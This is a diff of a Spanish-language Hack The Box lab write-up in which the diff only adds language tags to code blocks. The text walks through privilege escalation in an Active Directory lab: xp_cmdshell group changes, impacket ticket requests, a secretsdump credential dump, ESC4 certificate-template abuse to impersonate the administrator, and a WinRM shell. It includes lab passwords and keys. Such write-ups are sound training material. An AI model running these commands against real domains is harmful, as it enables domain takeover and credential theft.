 Siendo `SYSTEM` en el DC, lo más cómodo es meter a `c.carlssen` en `Administrators`, que en un controlador de dominio es el grupo integrado del dominio y [da acceso sin restricciones a los controladores y al dominio](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/understand-security-groups). Así sigo trabajando con una cuenta de la que tengo contraseña y sesión, en vez de ir lanzando cada cosa a través de la patata.
 
-```
+```sql
 xp_cmdshell C:\ProgramData\gp.exe -cmd "net localgroup administrators c.carlssen /add"
 ```
 
@@ -1123,7 +1123,7 @@ xp_cmdshell C:\ProgramData\gp.exe -cmd "net localgroup administrators c.carlssen
 
 El comando termina bien, pero pasa lo mismo que con la gMSA, que los tickets que tengo de `c.carlssen` son de antes y no llevan el grupo nuevo. Pido otro TGT y lo pruebo contra SMB.
 
-```
+```bash
 proxychains impacket-getTGT 'pong.htb/c.carlssen:A()DUJ!@414'
 KRB5CCNAME=c.carlssen.ccache proxychains -q netexec smb dc2.pong.htb --use-kcache
 ```
@@ -1136,7 +1136,7 @@ KRB5CCNAME=c.carlssen.ccache proxychains -q netexec smb dc2.pong.htb --use-kcach
 
 Con un administrador en DC2 toca vaciarle los bolsillos con `impacket-secretsdump`, autenticado con el ticket (`-k -no-pass`), y guardo la salida con `tee` porque la voy a necesitar.
 
-```
+```bash
 KRB5CCNAME=c.carlssen.ccache proxychains -q impacket-secretsdump -k -no-pass dc2.pong.htb | tee secretsdump_pong.txt
 ```
 
@@ -1160,7 +1160,7 @@ Ahí están su hash NT y sus claves Kerberos, entre ellas la `aes256-cts-hmac-sh
 
 Con la AES256 de `r.martinelli` hago lo mismo que con la gMSA y pido su TGT.
 
-```
+```bash
 proxychains impacket-getTGT pong.htb/r.martinelli -aesKey 61e48d17cfe9507a3095dfb84b218a4b803aa0984b123e432bc2a40fc5f7fe98
 ```
 
@@ -1168,7 +1168,7 @@ proxychains impacket-getTGT pong.htb/r.martinelli -aesKey 61e48d17cfe9507a3095df
 
 El ticket queda en `r.martinelli.ccache`, y lo pruebo contra el SMB de DC1 sin el `-q` para ver el recorrido de Kerberos.
 
-```
+```bash
 KRB5CCNAME=r.martinelli.ccache proxychains netexec smb dc1.ping.htb --use-kcache
 ```
 
@@ -1178,7 +1178,7 @@ Es el mismo salto entre realms que hacía `c.roberts`, pero al revés, primero e
 
 Ahora quiero saber qué puede hacer esta cuenta en `ping.htb`. Para que `bloodyAD` no se me líe con el cambio de realm le dejo preparado el ticket de `ldap/DC1.ping.htb` con [kvno](https://web.mit.edu/kerberos/krb5-latest/doc/user/user_commands/kvno.html), la utilidad de MIT Kerberos que pide el ticket de un servicio y lo guarda en el ccache (usa la librería del sistema, que ya conoce los dos realms). Después repito el `get writable`, ahora sobre `ping.htb` y como `r.martinelli`.
 
-```
+```bash
 KRB5CCNAME=r.martinelli.ccache proxychains -q kvno ldap/DC1.ping.htb@PING.HTB
 
 KRB5CCNAME=r.martinelli.ccache proxychains -q bloodyAD --host DC1.ping.htb -d ping.htb -k get writable
@@ -1196,7 +1196,7 @@ La teoría de ESC4 (los permisos sobre la plantilla y lo que hay que cambiarle) 
 
 Antes de meterle mano a `SmartcardAuthentication` quiero ver cómo está. Uso otra vez `certipy-ad find`, sin `-vulnerable` y con el ticket de `c.roberts`, que para leer plantillas sobra, y recorto la salida con un `grep -A 45`.
 
-```
+```bash
 KRB5CCNAME=c.roberts.ccache certipy-ad find -stdout -k -target dc1.ping.htb -dc-host dc1.ping.htb -dc-ip 10.129.93.192 | grep -A 45 'Template Name.*SmartcardAuthentication'
 ```
 
@@ -1206,7 +1206,7 @@ Está publicada y habilitada, vale para autenticarse (`Client Authentication: Tr
 
 Lo primero se arregla escribiendo un `1` en `msPKI-Certificate-Name-Flag` con `bloodyAD set object`, autenticado como `r.martinelli`. Ese valor pisa los indicadores que había y deja solo `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT`, el que permite al solicitante elegir el titular.
 
-```
+```bash
 KRB5CCNAME=r.martinelli.ccache proxychains -q bloodyAD --host DC1.ping.htb -d ping.htb -k set object 'CN=SmartcardAuthentication,CN=Certificate Templates,CN=Public Key Services,CN=Services,CN=Configuration,DC=ping,DC=htb' msPKI-Certificate-Name-Flag -v 1
 ```
 
@@ -1214,7 +1214,7 @@ KRB5CCNAME=r.martinelli.ccache proxychains -q bloodyAD --host DC1.ping.htb -d pi
 
 Para lo segundo doy control total sobre la plantilla con `add genericAll`, que incluye el derecho de inscripción. Se lo doy a mi viejo amigo `c.roberts`, por su SID, para pedir el certificado con la cuenta de `ping.htb` que ya venía usando contra esta CA.
 
-```
+```bash
 KRB5CCNAME=r.martinelli.ccache proxychains -q bloodyAD --host DC1.ping.htb -d ping.htb -k add genericAll 'CN=SmartcardAuthentication,CN=Certificate Templates,CN=Public Key Services,CN=Services,CN=Configuration,DC=ping,DC=htb' 'S-1-5-21-750635624-2058721901-1932338391-2617'
 ```
 
@@ -1222,7 +1222,7 @@ KRB5CCNAME=r.martinelli.ccache proxychains -q bloodyAD --host DC1.ping.htb -d pi
 
 Con la plantilla ya tuneada repito el `certipy-ad req` de ESC13 cambiando la plantilla y añadiendo dos opciones, `-upn` con el titular que quiero, `administrator@ping.htb`, y `-sid` con su SID, el del dominio acabado en `500`. El SID hace falta desde el parche [KB5014754](https://support.microsoft.com/en-us/topic/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers-ad2c23b0-15d8-4340-a468-4d4f3b188f16) de mayo de 2022, porque desde entonces la CA mete en los certificados la extensión `1.3.6.1.4.1.311.25.2` con el SID de la cuenta y el DC rechaza la autenticación si no coincide con el de quien se autentica.
 
-```
+```bash
 KRB5CCNAME=c.roberts.ccache certipy-ad req -k -target dc1.ping.htb -target-ip 10.129.93.192 -dc-host dc1.ping.htb -dc-ip 10.129.93.192 -ca ping-DC1-CA -template SmartcardAuthentication -upn administrator@ping.htb -sid 'S-1-5-21-750635624-2058721901-1932338391-500'
 ```
 
@@ -1230,7 +1230,7 @@ KRB5CCNAME=c.roberts.ccache certipy-ad req -k -target dc1.ping.htb -target-ip 10
 
 La CA me emite tan campante un certificado con el UPN `administrator@ping.htb` y el SID de `Administrator`, que `certipy` guarda en `administrator.pfx`. Con él me autentico por PKINIT igual que en ESC13.
 
-```
+```bash
 certipy-ad auth -pfx administrator.pfx -dc-ip 10.129.93.192
 ```
 
@@ -1238,7 +1238,7 @@ certipy-ad auth -pfx administrator.pfx -dc-ip 10.129.93.192
 
 `certipy` saca el TGT de `administrator@ping.htb` a `administrator.ccache`, y de paso su hash NT. Con ese ticket abro la sesión de WinRM en DC1, esta vez sin `proxychains` porque al KDC de `PING.HTB` llego directamente.
 
-```
+```bash
 KRB5CCNAME=administrator.ccache evil-winrm-py -i dc1.ping.htb -k
 ```
 
